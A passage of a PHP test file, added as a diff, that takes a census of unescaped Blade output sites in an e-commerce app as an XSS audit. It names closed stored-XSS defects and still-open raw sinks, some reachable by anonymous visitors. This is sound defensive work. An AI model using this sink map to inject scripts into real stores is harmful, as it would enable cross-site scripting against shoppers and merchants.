@@ -1,0 +1,1000 @@
+<?php
+
+namespace Tests\Unit\Security;
+
+use Tests\Support\Security\UnescapedOutputCensus as Census;
+use Tests\Support\StripsSourceComments;
+use Tests\TestCase;
+
+/**
+ * `GAP-370` / `J43` -- THE CENSUS THE OWNER MADE A PRECONDITION OF REMOVING THE `xss` STRIP.
+ * =================================================================================================
+ *
+ * THE DECISION THIS SERVES, verbatim: *"J43 -- Replace the strip with escaping on output. Stop
+ * mutating stored data: let the input through intact and rely on escaping at the point of display.
+ * Do it behind a census proving every affected surface escapes on output before removing the
+ * strip."*
+ *
+ * So this file answers one question -- **does every surface that renders panel-written input escape
+ * it?** -- and the answer is **NO**. `test_the_surfaces_that_render_input_without_escaping_are_the_
+ * known_set` names the ones that do not, and while that set is non-empty the strip stays:
+ * `App\Http\Middleware\XSS` is unchanged by the commit that adds this file, deliberately.
+ *
+ * HOW THE CLASSIFICATION WORKS, and why it is this way round.
+ * -------------------------------------------------------------------------------------------------
+ * `Census::safeShapes()` whitelists the expression shapes that are safe BECAUSE OF WHAT THEY ARE --
+ * `Form::`/`Html::` (konekt/html, every value through `e()`), `e()`, `RichText::clean()`, a
+ * translated literal, a paginator render. Everything else is unsafe BY DEFAULT and has to be named
+ * in `INVENTORY` below with one of eleven dispositions. That is CLAUDE.md §3's rule -- enumerate the
+ * SAFE set, because a list of dangerous spellings is always short by the one nobody thought of --
+ * and it is why `{!! $review->description !!}` could not hide behind "it looks like the others".
+ *
+ * **1,979 of the 2,357 raw-print sites are safe by shape. 378 are named here**, out of 1,358 Blade
+ * files of which 497 hold a raw print at all. That is the same order as the two earlier partial
+ * censuses recorded in `docs/security/P01-SECURITY-WORK-QUEUE.md` -- P1-SEC-75 §f counted the `{!!`
+ * lines, and P1-SEC-80 read *"the 405 lines left after the plainly server-made shapes were
+ * dropped"*. This one differs from both in being executable, in covering all three rendered view
+ * trees and the `<?=` spelling, and in carrying a disposition per site.
+ *
+ * WHAT A DISPOSITION IS NOT. It is a statement about WHAT the site prints, reached by reading the
+ * value's writer and the pins that already exist. It is not a proof that the site is unexploitable:
+ * `DISPOSITIONS` marks four of the eleven as *rendering input without escaping it*, and those are
+ * the finding, not the exception list.
+ *
+ * FOUR DEFECTS THIS CENSUS FOUND, none previously recorded. All four are CLOSED, in the commit
+ * after the one that added this file, each with its own failing test first
+ * (`tests/Feature/Security/StorefrontFreeTextEscapingTest`) -- so disposition `X` is now empty, the
+ * three views have left the inventory altogether, and `variantlist`'s eight sites stay in it as `E`
+ * because they still print markup, now escaped where it is built:
+ *
+ *   1. `themes/stylique/views/main_file.blade.php` printed `$review->description` raw and
+ *   2. `themes/techzonix/views/main_file.blade.php` printed the same column raw -- a **shopper's**
+ *      review text, written through `POST api/{slug}/add-review` (`ApiController::add_review()`),
+ *      on the storefront HOME page of every visitor. `themes/greentic` prints the identical value
+ *      with `{{ }}`, which is both the evidence that it was an accident and the fix.
+ *      `config('theme.active')` is `stylique`, so a store with an empty `theme_id` rendered the
+ *      affected copy.
+ *   3. `resources/views/front_end/pages/faq.blade.php` printed `$detail->answer` raw while printing
+ *      `$detail->question` with `{{ }}` nine lines above it. The editor behind both is
+ *      `Form::textarea` -- a plain field, not a rich-text one.
+ *   4. `App\Models\ProductVariant::variantlist()` concatenated a `ProductAttribute::name` and a
+ *      variant value into HTML with no escaping, and eight views print the result raw: the cart, the
+ *      cart sidebar, the checkout, the order detail, the order-list filter and the refund page,
+ *      plus two vendored `SkipCart` views. The attribute name is merchant- or staff-written through
+ *      the panel; the readers are shoppers.
+ *
+ * WHAT IS LEFT, AND IT IS NOT AN ESCAPING BUG. The 144 sites that still render typed input without
+ * escaping it are three design decisions rather than accidents: `R` is the rich-text feature (a
+ * product description, a page's content, a blog post, an e-mail template), `C` is code the merchant
+ * or operator supplies on purpose (custom CSS and JS, a pixel snippet, a chat widget), and `M` is a
+ * vendored module's own sink. So *"every affected surface escapes on output"* cannot become true by
+ * fixing views: it needs an owner disposition on those three classes, which is what the J43 report
+ * asks for. Until then the strip stays.
+ */
+final class UnescapedOutputCensusTest extends TestCase
+{
+    use StripsSourceComments;
+
+    /**
+     * The eleven dispositions. `rendersInput` is the J43 question: does this site put a value
+     * somebody typed into a page without escaping it?
+     *
+     * @var array<string, array{0: string, 1: bool}> code => [what it means, rendersInput]
+     */
+    private const DISPOSITIONS = [
+        'V' => ['a rendered Blade view, or a helper that returns one -- its own prints are sites in this census. Product::actionLinks/getProductPrice/ProductcardButton/productSalesPage/Manage*Price render front_end/hooks/*; getMenu/getSideMenu go through generateMenu(), which renders partision/menu-{tree,zones}', false],
+        'E' => ['escaped where the value is built, with a named pin: buildCategoryTree (CategoryTreeEscapingTest), metaKeywordSetting (MetaKeywordSettingEscapingTest), PosController (PanelFragmentStoredXssTest), currency_format_with_sym (CurrencySymbolTest), variantlist (StorefrontFreeTextEscapingTest), DocumentationRenderer::html, nl2br(e())', false],
+        'S' => ['a value the server makes -- a number, a date, an id, a route, a locale, or markup this view builds from one', false],
+        'L' => ['a library\'s own markup from a server-made argument: NoCaptcha, QrCode::generate, a barcode of an order id, the 2FA QR', false],
+        'J' => ['json_encode() into a <script> block. PHP escapes the solidus by default, so a value cannot close the block', false],
+        'F' => ['a flashed session message. CLASSIFIED FROM THE SINK, which is the weakest disposition here: the flashes these print are application sentences and validator messages, and a controller that flashed request text or an exception message into one would be a finding this census cannot see. P1-SEC-75 INT-2 is the known instance -- a module layout printing a flash inside a single-quoted JS string, where an apostrophe breaks out -- and it is recorded there as latent, not closed', false],
+        'T' => ['a theme setting: raw on output, but REFUSED at the writer by ThemeSettingValidator (ThemeConfigurationService::writeSettings). The control is the writer, not the strip', false],
+        'R' => ['RICH TEXT BY DESIGN -- a field the product edits as HTML and renders as HTML. The owner decision is P1-SEC-80 C-5, beside storecss/storejs', true],
+        'C' => ['CODE the merchant or operator supplies on purpose: custom CSS, custom JS, a pixel snippet, a chat widget', true],
+        'M' => ['a VENDORED module sink in packages/workdo/, printing typed text. Not editable here; a host-side override (resources/views/vendor/<namespace>/...) is the only route. CONTAINMENT IS PER SITE AND IS NOT "the module is activated": loadDynamicAddons() has no is_enable predicate, so a disabled module still registers its views, and LandingPage and LynomiaChat are in PackageServiceProvider::register()\'s $staticAddons and resolve with add_on_managers empty. 49 of these 65 sites are LandingPage\'s and render for an ANONYMOUS visitor on GET /, GET pricing, GET add-on and GET add-on/details/{slug}. See docs/security/J43-DISPOSITION-M-CORRECTION.md', true],
+        'X' => ['AN OPEN DEFECT: first-party, plain-text input, no design reason. The four this census found are closed; the code stays defined because it is what the next one gets', true],
+    ];
+
+    /** A sentence for the entries that need one beyond their disposition. */
+    private const NOTES = [
+        'resources/views/front_end/pages/cart-list.blade.php :: \\App\\Models\\ProductVariant::variantlist($product->variant_id)'
+            => 'one of the eight sites that print variantlist(). `E` because the helper now escapes the attribute name and the variant value -- the only fix that reaches the two vendored SkipCart views. StorefrontFreeTextEscapingTest',
+        'packages/workdo/ProductBarCode/src/resources/views/pages/qrcode.blade.php :: DNS1D::getBarcodeHTML($code, $barcode_type, 1, 30, $barcode_color)'
+            => 'the barcode VALUE and COLOUR are merchant-written, unlike the order-id barcodes classified L; P1-SEC-80 §h already records this module as printing a product name raw',
+    ];
+
+    /**
+     * The 378 raw prints that are not safe by shape, each with its disposition.
+     *
+     * Keyed `path :: expression` and not by line number: an absolute line citation goes stale on
+     * any insertion above it (CLAUDE.md §3), and a disposition is about WHAT is printed. Two
+     * identical expressions in one file share one entry.
+     *
+     * @var array<string, string>
+     */
+    private const INVENTORY = [
+        'packages/workdo/AuctionProduct/src/resources/views/auctionorder/shippinglabel.blade.php :: DNS1D::getBarcodeHTML($order[\'order_id\'], \'C128\')' => 'L',
+        'packages/workdo/AuctionProduct/src/resources/views/index.blade.php :: $msg' => 'F',
+        'packages/workdo/AuctionProduct/src/resources/views/pages/auction_product_detail.blade.php :: $product->description' => 'R',
+        'packages/workdo/AuctionProduct/src/resources/views/pages/auction_slider.blade.php :: \\App\\Models\\Product::actionLinks($slug, $item)' => 'V',
+        'packages/workdo/AuctionProduct/src/resources/views/pages/auction_slider.blade.php :: currency_format_with_sym($bid_amount)' => 'E',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template1.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template10.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0 , \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template2.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template3.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template4.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template5.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template6.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template7.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template8.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/AutomaticOrderPrinting/src/resources/views/template/template9.blade.php :: DNS2D::getBarcodeHTML( route(\'shippinglabel.pdf\', [ \'id\' => $order[\'id\'] ?? 0, \'template\' => \'template1\', \'color\' => \'#fff\', ]), \'QRCODE\', 2, 2, )' => 'L',
+        'packages/workdo/BoostSales/src/resources/views/pages/boostSalesModelPopup.blade.php :: \\App\\Models\\Product::getProductPrice($item, $store ?? null)' => 'V',
+        'packages/workdo/Campaigns/src/resources/views/analytics.blade.php :: json_encode($devicearray)' => 'J',
+        'packages/workdo/Campaigns/src/resources/views/superAdmin/campaigns.blade.php :: $settings[\'product_campaign_description\']' => 'M',
+        'packages/workdo/Campaigns/src/resources/views/superAdmin/campaigns.blade.php :: $settings[\'product_campaign_heading\']' => 'M',
+        'packages/workdo/DigitalProduct/src/resources/views/index.blade.php :: $msg' => 'F',
+        'packages/workdo/EMailBox/src/resources/views/mail/create.blade.php :: $message->getHTMLBody(true)' => 'M',
+        'packages/workdo/EMailBox/src/resources/views/mail/email_template.blade.php :: $content' => 'M',
+        'packages/workdo/EMailBox/src/resources/views/mail/reply.blade.php :: $message->getHTMLBody(true)' => 'M',
+        'packages/workdo/EMailBox/src/resources/views/mail/show.blade.php :: $message->getHTMLBody(true)' => 'M',
+        'packages/workdo/GoogleAuthentication/src/resources/views/setting/tab_form.blade.php :: $data[\'google2fa_url\']' => 'L',
+        'packages/workdo/Helpdesk/src/resources/views/helpdesk_ticket/master.blade.php :: $message' => 'F',
+        'packages/workdo/Helpdesk/src/resources/views/helpdesk_ticket/show.blade.php :: $conversion->description' => 'M',
+        'packages/workdo/Helpdesk/src/resources/views/helpdesk_ticket/show.blade.php :: $ticket->description' => 'M',
+        'packages/workdo/Helpdesk/src/resources/views/helpdesk_ticket/ticket_reply.blade.php :: $conversion->description' => 'M',
+        'packages/workdo/Helpdesk/src/resources/views/helpdesk_ticket/ticket_reply.blade.php :: $ticket->description' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/landingpage/qr_code/QR.blade.php :: json_encode(url(\'/\'))' => 'J',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $page[\'menubar_page_contant\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $page[\'menubar_page_name\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $setting[\'color\'] ?? \'linear-gradient(141.55deg, rgba(240, 244, 243, 0) 3.46%, #ffffff 99.86%)\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $settings[\'joinus_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $settings[\'joinus_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $settings[\'site_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $settings[\'topbar_notification_msg\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $testimonial->testimonials_description' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $testimonial->testimonials_designation' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/custompage.blade.php :: $testimonial->testimonials_title' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/dash_qr_scripts.blade.php :: json_encode(url(\'/\'))' => 'J',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $message' => 'F',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $setting[\'color\'] ?? \'linear-gradient(141.55deg, rgba(240, 244, 243, 0) 3.46%, #ffffff 99.86%)\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $settings[\'joinus_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $settings[\'joinus_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $settings[\'plan_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $settings[\'plan_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $settings[\'site_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $settings[\'topbar_notification_msg\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/landingpage.blade.php :: $value->description' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/marketplace.blade.php :: $admin_settings[\'custom_color\'] ?? \'theme-3\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/marketplace.blade.php :: $settings[\'all_rights_reserve_text\'] ?? \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/marketplace.blade.php :: $settings[\'all_rights_reserve_website_name\'] ?? \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/marketplace.blade.php :: $settings[\'all_rights_reserve_website_url\'] ?? \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/marketplace.blade.php :: $settings[\'footer_description\'] ?? \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/marketplace.blade.php :: $settings[\'joinus_description\'] ?? \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/marketplace.blade.php :: $settings[\'joinus_heading\'] ?? \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/marketplace.blade.php :: $settings[\'topbar_notification_msg\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: !empty($settings[\'faq_description\']) ? $settings[\'faq_description\'] : \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: !empty($settings[\'faq_heading\']) ? $settings[\'faq_heading\'] : \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: $value[\'review_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: $value[\'review_header_tag\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: $value[\'review_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: $value[\'review_live_demo_button_text\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: $value[\'review_live_demo_link\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: NoCaptcha::display()' => 'L',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: NoCaptcha::renderJs()' => 'L',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: isset($value[\'faq_answer\']) ? $value[\'faq_answer\'] : \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/layouts/pricing.blade.php :: isset($value[\'faq_questions\']) ? $value[\'faq_questions\'] : \'\'' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $card[\'description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $card[\'title\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'addon_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'addon_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'dedicated_theme_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'dedicated_theme_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'pricing_plan_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'pricing_plan_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'product_main_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'whychoose_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $marketplace[\'whychoose_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $value[\'dedicated_theme_section_description\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $value[\'dedicated_theme_section_heading\']' => 'M',
+        'packages/workdo/LandingPage/src/Resources/views/marketplace/index.blade.php :: $value[\'title\']' => 'M',
+        'packages/workdo/LotteryPrizes/src/resources/views/admin/lottery-order/shippinglabel.blade.php :: DNS1D::getBarcodeHTML($order->product_order_id, \'C128\')' => 'L',
+        'packages/workdo/LotteryPrizes/src/resources/views/theme/lottery_product_detail.blade.php :: strip_tags($product->description)' => 'S',
+        'packages/workdo/LotteryPrizes/src/resources/views/theme/lottery_product_detail.blade.php :: strip_tags($product->detail) ?? \'\'' => 'S',
+        'packages/workdo/LotteryPrizes/src/resources/views/theme/lottery_product_detail.blade.php :: strip_tags($product->specification) ?? \'\'' => 'S',
+        'packages/workdo/LotteryPrizes/src/resources/views/theme/product_slider.blade.php :: currency_format_with_sym($lottery->ticket_price ?? 0)' => 'E',
+        'packages/workdo/Marketing/src/resources/views/appointments/add_note.blade.php :: $appointment->note' => 'M',
+        'packages/workdo/Marketing/src/resources/views/card/theme1/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme1/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme10/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme10/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme11/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme11/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme12/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme12/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme13/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme13/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme14/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme14/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme15/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme15/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme16/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme16/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme17/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme17/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme18/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme18/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme19/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme19/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme2/index.blade.php :: $company_setting[\'customjs\']' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme2/index.blade.php :: $message' => 'F',
+        'packages/workdo/Marketing/src/resources/views/card/theme2/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme2/index.blade.php :: $store->industry' => 'M',
+        'packages/workdo/Marketing/src/resources/views/card/theme2/index.blade.php :: json_encode($a)' => 'J',
+        'packages/workdo/Marketing/src/resources/views/card/theme2/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme20/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme20/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme21/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme3/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme3/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme4/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme4/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme5/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme5/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme6/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme6/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme7/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme7/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme8/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme8/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme9/index.blade.php :: $script' => 'C',
+        'packages/workdo/Marketing/src/resources/views/card/theme9/index.blade.php :: stripslashes($custom_html)' => 'C',
+        'packages/workdo/Marketing/src/resources/views/contacts/add_note.blade.php :: $contact->note' => 'M',
+        'packages/workdo/Marketing/src/resources/views/layouts/theme_script.blade.php :: $message' => 'F',
+        'packages/workdo/Marketing/src/resources/views/layouts/theme_script.blade.php :: Appoinment::Marketing(\'customjs\')' => 'C',
+        'packages/workdo/Marketing/src/resources/views/layouts/theme_script.blade.php :: json_encode($a)' => 'J',
+        'packages/workdo/PDFVouchers/src/resources/views/mail_setting/coupen_mail.blade.php :: $data[\'content\']' => 'M',
+        'packages/workdo/ProductAffiliate/src/resources/views/pages/tabs_view.blade.php :: $setting->guideline' => 'M',
+        'packages/workdo/ProductBarCode/src/resources/views/pages/qrcode.blade.php :: DNS1D::getBarcodeHTML($code, $barcode_type, 1, 30, $barcode_color)' => 'M',
+        'packages/workdo/ProductCatelog/src/resources/views/product-catelog/send_email.blade.php :: $product->description' => 'R',
+        'packages/workdo/ProductCompare/src/resources/views/pages/product_compare.blade.php :: $product->description' => 'R',
+        'packages/workdo/ProductCompare/src/resources/views/pages/product_compare.blade.php :: \\App\\Models\\Product::getProductPrice($product, $store)' => 'V',
+        'packages/workdo/ProductReview/src/resources/views/product-review/create.blade.php :: $category[\'name\']' => 'E',
+        'packages/workdo/ProductReview/src/resources/views/product-review/edit.blade.php :: $cat[\'name\']' => 'E',
+        'packages/workdo/ProductsPDF/src/resources/views/pdf/product_pdf.blade.php :: DNS2D::getBarcodeHTML(url($store->slug.\'/product/\'.($product->slug ?? \'\')), "QRCODE",2,2)' => 'L',
+        'packages/workdo/ProductsPDF/src/resources/views/pdf/product_pdf.blade.php :: strip_tags($product->description)' => 'S',
+        'packages/workdo/ProductsPDF/src/resources/views/pdf/product_pdf.blade.php :: strip_tags($product->detail)' => 'S',
+        'packages/workdo/ProductsPDF/src/resources/views/pdf/product_pdf.blade.php :: strip_tags($product->specification)' => 'S',
+        'packages/workdo/ReviewReminder/src/resources/views/review/order_review.blade.php :: $message' => 'F',
+        'packages/workdo/SkipCart/src/resources/views/theme/skip_cart_button.blade.php :: json_encode($button_link)' => 'J',
+        'packages/workdo/SkipCart/src/resources/views/theme/skip_cart_button.blade.php :: json_encode($checkout_setting)' => 'J',
+        'packages/workdo/SkipCart/src/resources/views/theme/sticky-checkout-view.blade.php :: \\App\\Models\\ProductVariant::variantlist($item->variant_id)' => 'E',
+        'packages/workdo/SkipCart/src/resources/views/theme/sticky-product-list.blade.php :: \\App\\Models\\ProductVariant::variantlist($item->variant_id)' => 'E',
+        'packages/workdo/SpinToWinReward/src/resources/views/theme/create.blade.php :: $labelsJson' => 'J',
+        'packages/workdo/TawktoMessenger/src/resources/views/pages/widget.blade.php :: $setting[\'tawk_to_messenger\'] ?? \'\'' => 'C',
+        'packages/workdo/Wizzchat/src/resources/views/pages/widget.blade.php :: $setting[\'wizzchat_messenger\'] ?? \'\'' => 'C',
+        'resources/views/auth/forgot-password.blade.php :: NoCaptcha::display((isset($adminSetting[\'cust_darklayout\']) && $adminSetting[\'cust_darklayout\'] == \'on\')? [\'data-theme\' => \'dark\'] : [])' => 'L',
+        'resources/views/auth/forgot-password.blade.php :: NoCaptcha::renderJs()' => 'L',
+        'resources/views/auth/login.blade.php :: NoCaptcha::display((isset($adminSetting[\'cust_darklayout\']) && $adminSetting[\'cust_darklayout\'] == \'on\') ? [\'data-theme\' => \'dark\'] : [])' => 'L',
+        'resources/views/auth/login.blade.php :: NoCaptcha::renderJs()' => 'L',
+        'resources/views/auth/register.blade.php :: NoCaptcha::display((isset($adminSetting[\'cust_darklayout\']) && $adminSetting[\'cust_darklayout\'] == \'on\') ? [\'data-theme\' => \'dark\'] : [])' => 'L',
+        'resources/views/auth/register.blade.php :: NoCaptcha::renderJs()' => 'L',
+        'resources/views/auth/reset-password.blade.php :: NoCaptcha::display((isset($adminSetting[\'cust_darklayout\']) && $adminSetting[\'cust_darklayout\'] == \'on\') ? [\'data-theme\' => \'dark\'] : [])' => 'L',
+        'resources/views/auth/reset-password.blade.php :: NoCaptcha::renderJs()' => 'L',
+        'resources/views/auth/verify-email.blade.php :: NoCaptcha::display((isset($adminSetting[\'cust_darklayout\']) && $adminSetting[\'cust_darklayout\'] == \'on\') ? [\'data-theme\' => \'dark\'] : [])' => 'L',
+        'resources/views/auth/verify-email.blade.php :: NoCaptcha::renderJs()' => 'L',
+        'resources/views/category/create.blade.php :: $category[\'name\']' => 'E',
+        'resources/views/category/edit.blade.php :: $cat[\'name\']' => 'E',
+        'resources/views/components/dashboard-card.blade.php :: $icon' => 'S',
+        'resources/views/components/product-card.blade.php :: \\App\\Models\\Product::ProductcardButton($store->slug, $product)' => 'V',
+        'resources/views/components/product-card.blade.php :: \\App\\Models\\Product::actionLinks( $store, $product)' => 'V',
+        'resources/views/components/product-card.blade.php :: \\App\\Models\\Product::getProductPrice($product, $store)' => 'V',
